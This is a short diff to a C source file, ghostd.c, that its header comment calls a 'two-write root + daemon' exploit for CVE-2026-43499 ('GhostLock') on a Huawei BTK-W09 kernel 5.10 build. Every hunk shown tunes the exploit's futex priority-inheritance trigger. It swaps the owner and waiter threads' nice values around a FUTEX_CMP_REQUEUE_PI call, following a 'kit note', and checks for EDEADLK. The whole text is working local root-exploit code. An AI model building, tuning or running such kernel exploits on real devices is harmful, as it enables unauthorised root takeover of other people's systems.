@@ -1,7 +1,8 @@
 /* ghostd.c — GhostLock (CVE-2026-43499) two-write root + daemon
  * Target: Huawei BTK-W09, kernel 5.10.136-gee92b77a949c-dirty
- * Restored original trigger topology from exploit_2write.c:
- * owner nice 19, waiter nice 15 via setpriority, sched_setattr only in helper_fn.
+ * Priority split aligned to kit note:
+ *   Owner runs at nice 15 and blocks on cycle_futex.
+ *   Main sets Waiter nice to 19 immediately before FUTEX_CMP_REQUEUE_PI.
  */
 #define _GNU_SOURCE
 #include <stdio.h>
@@ -292,7 +293,8 @@ static void *helper_fn(void *arg){
 }
 
 static void *owner_fn(void *a){ (void)a; pid_t t=(pid_t)syscall(SYS_gettid);
-    setpriority(PRIO_PROCESS,0,19);
+    /* Kit: O runs at nice 15 and blocks on cycle_futex */
+    setpriority(PRIO_PROCESS,0,15);
     __atomic_store_n(&futex2,(uint32_t)t,__ATOMIC_RELEASE);
     __atomic_store_n(&o_ready,1,__ATOMIC_RELEASE);
     while(!__atomic_load_n(&w_ready,__ATOMIC_ACQUIRE)) sched_yield();
@@ -391,7 +393,9 @@ int main(int argc, char **argv){
     pthread_create(&w,NULL,waiter_fn,NULL);
     pthread_create(&h,NULL,helper_fn,NULL);
     while(!__atomic_load_n(&w_waiting,__ATOMIC_ACQUIRE)) sched_yield();
-    usleep(40000); setpriority(PRIO_PROCESS,w_tid,15);
+    usleep(40000);
+    /* Kit: M sets W's nice to 19 immediately before FUTEX_CMP_REQUEUE_PI */
+    setpriority(PRIO_PROCESS,w_tid,19);
 
     long ret=xfutex(&futex1,FCRQ,1,(void*)(uintptr_t)1,&futex2,0);
     if(ret!=-1||errno!=EDEADLK){pr("[!] no EDEADLK (ret=%ld errno=%d)\n",ret,errno);return 1;}
